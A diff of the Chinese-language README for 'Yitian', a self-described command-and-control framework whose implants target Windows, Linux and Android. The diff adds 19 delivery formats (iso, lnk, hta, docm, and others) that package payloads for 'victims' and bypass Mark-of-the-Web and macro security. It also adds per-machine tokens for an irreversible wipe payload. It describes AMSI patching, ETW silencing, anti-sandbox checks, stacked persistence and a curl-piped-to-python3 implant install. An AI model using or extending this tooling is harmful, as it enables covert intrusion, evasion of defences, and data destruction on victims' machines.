@@ -1,10 +1,10 @@
 # 倚天剑 · Yitian
 
-**版本 1.0.0** · 变更记录见 [CHANGELOG.md](CHANGELOG.md) · 许可证 [MIT](LICENSE)
+**版本 1.0.1** · 变更记录见 [CHANGELOG.md](CHANGELOG.md) · 许可证 [MIT](LICENSE)
 
 自研 C2（Command & Control）框架。一套 team server + 多传输植入体 + Web 控制台，
-服务端纯标准库（不装任何第三方包也能跑），植入体可编成 C# 原生 exe（加壳约 156 KB）、
-Linux 单文件 .py（约 74 KB）或 Android APK（约 36 KB）。
+服务端纯标准库（不装任何第三方包也能跑），植入体可编成 C# 原生 exe（加壳约 153 KB）、
+Linux 单文件 .py（约 70 KB）或 Android APK（约 36 KB）。
 
 对接自研图形化分控的 REST 接口见 **[docs/api-v2.md](docs/api-v2.md)**。
 
@@ -138,6 +138,11 @@ sysinfo
 | `relay` | 通过另一个植入体中转进来的（P2P 子节点） |
 
 会话 ID 是稳定的：同一份载荷、同一台机器，重连后 ID 不变，可以直接写进脚本。
+同一份载荷投到不同机器上会各自生成不同 ID（按 `host_uid` 派生），
+所以脚本里用主机名索引比用 ID 索引更耐改。
+
+会话标题栏尾部有一小段 `hu:`，那是这台机器的 `host_uid` 前 8 位。
+它同时是 `wipe` 令牌的来源（`WIPE-` + 这 8 位），每台机器不同。
 
 ## 2.2 中间 · 终端
 
@@ -237,8 +242,8 @@ ssh -o ProxyCommand="nc -X 5 -x 127.0.0.1:1080 %h %p" user@10.0.0.50
 
 | 选项 | 体积 | 目标机要求 | 什么时候选 |
 |---|---|---|---|
-| C# 原生 exe | 约 156 KB（裸 365 KB） | .NET Framework 4.0+ | Windows 目标，默认选它 |
-| Linux 单文件 .py | 约 74 KB | python3（目标机需自带解释器） | Linux 目标 |
+| C# 原生 exe | 约 153 KB（裸 352 KB） | .NET Framework 4.0+ | Windows 目标，默认选它 |
+| Linux 单文件 .py | 约 70 KB | python3（目标机需自带解释器） | Linux 目标 |
 | Android APK | 约 36 KB | Android 5.0+ | 手机 |
 
 上表的体积是构建时的真实产物大小，控制台从 `/api/env` 的 `sizes` 字段读同一份数据渲染。
@@ -328,19 +333,46 @@ Linux 单文件 .py 对应的行为
 
 ## 2.7 右侧 · 投递
 
-把载荷包成一个点开就执行的文件。9 种形态：
+把载荷包成一个点开就执行的文件。19 种形态，按网关能拦什么来分组：
+
+**容器型** —— 一个文件自带载荷，目标只需双击或解压
+
+| 形态 | 原理 | 适用 |
+|---|---|---|
+| `iso` | 光盘镜像，Win10/11 双击挂载 | 绕过 Mark-of-the-Web，最稳 |
+| `img` | 磁盘镜像，同 iso | 网关只拦 `.iso` 时换这个 |
+| `zip` | 压缩包（lnk + 隐藏载荷 + 诱饵目录） | 任何 Windows 都能用 |
+
+**解释器型** —— 系统自带宿主直接执行
 
 | 形态 | 原理 | 适用 |
 |---|---|---|
 | `hta` | HTML Application，`mshta.exe` 解释 | 最通用，双击就执行 |
-| `scr` | 屏保程序（exe 改扩展名） | 伪装成屏保 |
-| `iso` | 光盘镜像，Win10/11 双击挂载 | 绕过 Mark-of-the-Web |
+| `htm` | HTML 网页，内嵌浏览器打开触发 ActiveX | 伪装成帮助文件 |
 | `vbs` | VBScript，`wscript` 执行 | 老系统兼容好 |
+| `vbe` | VBScript 编码版 | 绕过只查 `.vbs` 的过滤 |
 | `wsf` | Windows Script File，XML 分节 | 能塞更大载荷 |
+| `js` | JScript，`wscript` 执行 | — |
+| `jse` | JScript 编码版 | 绕过只查 `.js` 的过滤 |
+| `bat` | 批处理，`certutil` 解码落盘 | 无脚本宿主限制时最直接 |
+| `ps1` | PowerShell，`FromBase64String` 落盘 | 域内默认放行 |
+
+**直接可执行型**
+
+| 形态 | 原理 | 适用 |
+|---|---|---|
+| `scr` | 屏保程序（exe 改扩展名） | 伪装成屏保 |
+| `lnk` | 快捷方式，指向载荷或 UNC | 体积最小，不触发 MOTW |
+
+**文档 / 外壳型**
+
+| 形态 | 原理 | 适用 |
+|---|---|---|
 | `docm` | Word + DDE 字段 | 打开即触发，绕宏安全设置 |
 | `pdf` | PDF + OpenAction JavaScript | 阅读器弹窗触发 |
 | `url` | Internet 快捷方式 | 指向 UNC 路径 |
 | `scf` | Shell Command File | 资源管理器里直接执行 |
+| `reg` | 注册表文件 | 导入即写启动项 |
 
 用法：选形态 → 选载荷 → 填受害者看到的文件名 → 生成。
 
@@ -429,6 +461,20 @@ shell cmd="wmic product get name,version" timeout=120
 - `kill` 关掉当前进程。自启动还在，重启机器又活
 - `selfdestruct` 彻底消失。反取证跑一遍、拆驻留、删自身和所有副本、然后退出
 
+### wipe 令牌按机器算
+
+`wipe` 是不可逆的破坏性载荷，所以要求一个确认令牌，令牌不对植入体直接拒绝。
+
+1.0.1 起令牌是 `WIPE-` + **本机** `host_uid` 前 8 位，在会话标题栏的 `hu:`
+后面就能看到。此前按 `build_id` 算，同一份载荷投到几台机器上令牌完全一样——
+勾错了机器也照清，且没有第二次机会。
+
+多选下发时控制台会逐台核对令牌，对不上的列出来二次确认。这些机器
+最后会被植入体拒绝（不会误伤），但白跑一趟不如在下发前拦下来。
+
+老载荷（1.0.0）没有 `host_uid`，令牌仍按 `build_id` 算，控制台跳过核对，
+交给植入体自己判。
+
 ### 能力扩展
 
 基础版（`lite`）只带上面这些核心命令，其余靠运行时注入：
@@ -452,7 +498,7 @@ shell cmd="wmic product get name,version" timeout=120
 | `reg` | `regread` `regwrite` `regdel` | 注册表读写删 |
 | `collect` | `collect` | 情报收集（主机/软件/自启动/服务/USB 历史/凭据线索） |
 
-分包的原因：体积就是特征。核心能力全部内置在 156 KB 的壳里，
+分包的原因：体积就是特征。核心能力全部内置在 153 KB 的壳里，
 更大的能力按包下发、用完卸掉，不必让常驻样本一直背着全部代码。
 
 ## 3.2 服务端 CLI（PowerShell）
@@ -597,9 +643,15 @@ python -m yitian.server.cli gen --host 1.2.3.4 --transport http --mode beacon --
 - 主用 `tcp` 那条：实时操作、跳板、传文件
 - `http` 那条当备份：tcp 断了它还在，30 秒后自己回来
 
-不要用同一份载荷反复投。服务端按 `build_id` 复用会话，
-同一 build 的 http 会话和 tcp 会话会互相顶掉 channel（已加 transport 判断，不会串，
-但会看到两个会话抢同一个身份）。一个传输一份载荷。
+同一份载荷投到多台机器上也没问题。1.0.1 起握手层带了 `host_uid`
+（从 `MachineGuid` / `/etc/machine-id` 派生），服务端按它区分主机，
+同一出口 IP 后面的几台机器各占一条会话，不会互相顶 `channel`。
+
+一个传输一份载荷这条仍然成立：同一台机器上 tcp 和 http 两份载荷
+`build_id` 不同，本来就是两个会话，不会串。
+
+1.0.0 及更早的载荷没有 `host_uid`，同 NAT 多机仍会互顶。要修复效果
+得重新生成载荷，见 [CHANGELOG.md](CHANGELOG.md) 的升级说明。
 
 ## 4.2 P2P 中继：不暴露的服务端
 
@@ -634,7 +686,7 @@ python -m yitian.server.cli gen --host 10.0.0.5 --port 9101 --name yj_child
 做法：基础命令编进壳里，扩展能力做成包，上线后按需注入。
 
 ```powershell
-# 构建基础版（156 KB，94 条内置命令够用）
+# 构建基础版（153 KB，94 条内置命令够用）
 python -m yitian.server.cli gen --host 1.2.3.4 --lang cs --name yj_slim
 
 # 上线后按需注入
@@ -1005,7 +1057,7 @@ python -m yitian.server.cli gen --host 127.0.0.1 --lang cs --debug --console --n
 |---|---|---|
 | 传输类型不对 | 会话标 `http` 却想做交互操作 | HTTP 是轮询，等 sleep 秒才有结果 |
 | 会话已死但没刷新 | 左侧还显示绿 | 点「刷新」 |
-| 两个会话抢同一 build_id | 有两条记录，一条永远超时 | 删掉旧的，或重新生成不同 `--name` 的载荷 |
+| 两个会话抢同一 build_id | 有两条记录，一条永远超时 | 1.0.1 起带 `host_uid` 的载荷已不会这样；老载荷重新生成 |
 | 植入体卡在长命令里 | 上一条命令还没返回 | 等，或 `kill` 重来 |
 
 ## 6.3 文件下载回来是 0 字节 / 乱码
@@ -1092,15 +1144,46 @@ psk 拌进 IKM 后，没有 `build_token` 算不出会话密钥。
 不用 TLS 的原因：ClientHello 指纹特征太强，且需要证书（自签被拦，真证书要域名）。
 自研协议跑在 TLS 之下，流量特征就是随机字节；配合 HTTP 传输才有正常网页流量的外形。
 
+### HELLO 的两种长度
+
+`HELLO` 尾部是 `build_id`，1.0.1 起再追加 `host_uid`，所以有两种长度：
+
+| 版本 | 长度 | 结构 |
+|---|---|---|
+| v2 | 67 | `MAGIC(2) \| ver(1) \| c_eph_pub(32) \| c_nonce(16) \| build_id(16)` |
+| v3 | 83 | 同上 + `host_uid(16)` |
+
+服务端先读 3 字节，看第 3 字节的版本号决定后面还要读多少，所以两种载荷
+可以混跑。`ACK` 长度不变（83），但里面的版本号回显 `HELLO` 的版本，
+植入体据此知道该用哪份 transcript 校验 `HMAC`——写死 `v2` 会让 v3 载荷
+验签失败，而这个失败看起来和「PSK 不对」一模一样，很难查。
+
+`host_uid` 必须放在握手层，不能挪到 `REGISTER`。TCP 的会话复用决策发生在
+握手之后、`REGISTER` 之前：同 NAT 两台机器 IP 相同，第二条连接进来时
+服务端还没看到 `REGISTER`，只能按 IP 判成同一台，把第一台的 `channel`
+顶掉。等 `REGISTER` 带着 `host_uid` 到了，第一台已经掉线了，救不回来。
+
 ## 7.2 会话 ID 确定性派生
 
 HTTP 轮询模式下，植入体第一次请求时服务端还没有握手状态，不知道它是谁。
 
-做法：`session_id = SHA256(build_id)[:8]` 的十六进制，确定性派生。
+做法：确定性派生，三档按信息量递进。
+
+| 档 | 派生式 | 什么时候用 |
+|---|---|---|
+| 1 | `SHA256("yj-sid" \| build_id)[:16]` | 只有 `build_id`，最老的路子 |
+| 2 | `SHA256("yj-sid2" \| build_id \| ip)[:16]` | 有 `build_id` 和 IP，同 build 不同机器能分开 |
+| 3 | `SHA256("yj-sid3" \| build_id \| host_uid)[:16]` | 有 `host_uid`，1.0.1 起的默认 |
+
+三档的好处是：
 
 - 服务端重启后，同一份载荷重连还是同一个会话 ID
 - 多个 HTTP 请求并发到达时不会创建多个会话
 - 植入体自己在请求头里带 `X-Yj-Session`，服务端可以直接索引
+- 同一出口 IP 后面几台机器（NAT、公司网关、云主机跳板）能各自分开，
+  第 2 档在这种情况下会撞
+
+`host_uid` 为空时自动退回第 1 档，所以 1.0.0 的老载荷不需要改。
 
 ## 7.3 任务状态机
 
@@ -1148,7 +1231,7 @@ yitian/
 │   ├── linux_builder.py    Linux 轨：单 .py，curl|python3 一行命令
 │   ├── android_builder.py  APK 生成
 │   ├── plugins.py          7 个运行时能力包
-│   ├── delivery.py         9 种投递形态生成
+│   ├── delivery.py         19 种投递形态生成
 │   ├── bait.py             投递伪装（20 种文档图标 + 隐藏目录 + lnk）
 │   ├── lnk.py              手写 MS-SHLLINK
 │   ├── transfer.py         文件传输 / loot 管理
@@ -1157,7 +1240,7 @@ yitian/
 ├── implant/
 │   ├── agent.py            植入体：4 种传输 + Executor + 主循环
 │   └── ops.py              自运维：持久化 / 隐藏迁移 / 自毁 / 传播
-tests/                      14 个测试套件
+tests/                      16 个测试套件
 tools/                      运维与调试脚本
 ```
 
@@ -1217,7 +1300,7 @@ tools/                      运维与调试脚本
 | 层面 | 手段 | 效果 |
 |---|---|---|
 | 静态 | AST 压缩 + lzma + ChaCha20 + 多态 stub | 无源码、无字符串特征、每次哈希不同 |
-| 体积 | 加壳后 156 KB（裸 365 KB，压到 43%） | 壳把源码与字符串特征一起吃掉 |
+| 体积 | 加壳后 153 KB（裸 352 KB，压到 44%） | 壳把源码与字符串特征一起吃掉 |
 | 运行时 | 去 hook / AMSI 补丁 / ETW 静音 / PEB 伪装 | 绕过用户态检测 |
 | 行为 | 反沙箱门禁 + 长休眠 | 熬过自动分析 |
 | 持久化 | 6 种手法叠加 | 单点被清还有备份 |
@@ -1333,12 +1416,12 @@ Get-ChildItem tests\test_*.py | ForEach-Object {
 }
 ```
 
-14 个套件：
+16 个套件：
 
 | 套件 | 覆盖 |
 |---|---|
 | `test_crypto` | RFC 7748 / 8439 / 5869 向量 |
-| `test_protocol` | 握手、重放、分片、无 PSK 冒充被拒 |
+| `test_protocol` | 握手、重放、分片、无 PSK 冒充被拒、v2/v3 双版本兼容 |
 | `test_crypto_concurrent` | 16 线程 × 500 帧，nonce 唯一性 |
 | `test_e2e` | TCP 端到端 |
 | `test_http_socks` | HTTP beacon + SOCKS5 回显 |
@@ -1350,7 +1433,17 @@ Get-ChildItem tests\test_*.py | ForEach-Object {
 | `test_bruteforce_gc` | 爆破记录表过期回收 |
 | `test_confine` | 命令白名单与路径约束 |
 | `test_registry_cap` | 会话注册表容量上限与淘汰 |
-| `test_cs_build` | C# 载荷真实 csc 编译（明文 + 加壳），校验 v2 标记已编入、加壳后不可见 |
+| `test_multi_session` | 同 build 多机、同 NAT 双机、漫游换 IP、rekey、重启恢复、老库迁移、wipe 令牌按机 |
+| `test_sizes` | 载荷体积与 README / PPT 上的数字一致 |
+| `test_cs_build` | C# 载荷真实 csc 编译（明文 + 加壳），校验 v2 标记与 `host_uid` 已编入、加壳后不可见 |
+
+`test_multi_session` 值得单独说一句：它盖的是「同一份载荷投多台机器」
+这条主用法。同 NAT 双机、同机换 build、重连换 IP 三种场景都会让
+「上线成功但命令全超时」，而界面上看不出任何异常——机器是绿的。
+这类 bug 靠手点发现不了，只能靠用例。
+
+`test_sizes` 是把文档里的数字也纳入测试。行数、体积这类东西
+改代码时不会有人记得同步，写进断言就变成失败而不是错话。
 
 测试构建的植入体显式带 `autopersist=False, autohide=False`，
 不会在开发机写隐藏副本和 HKCU Run。早期版本没带这两个参数，
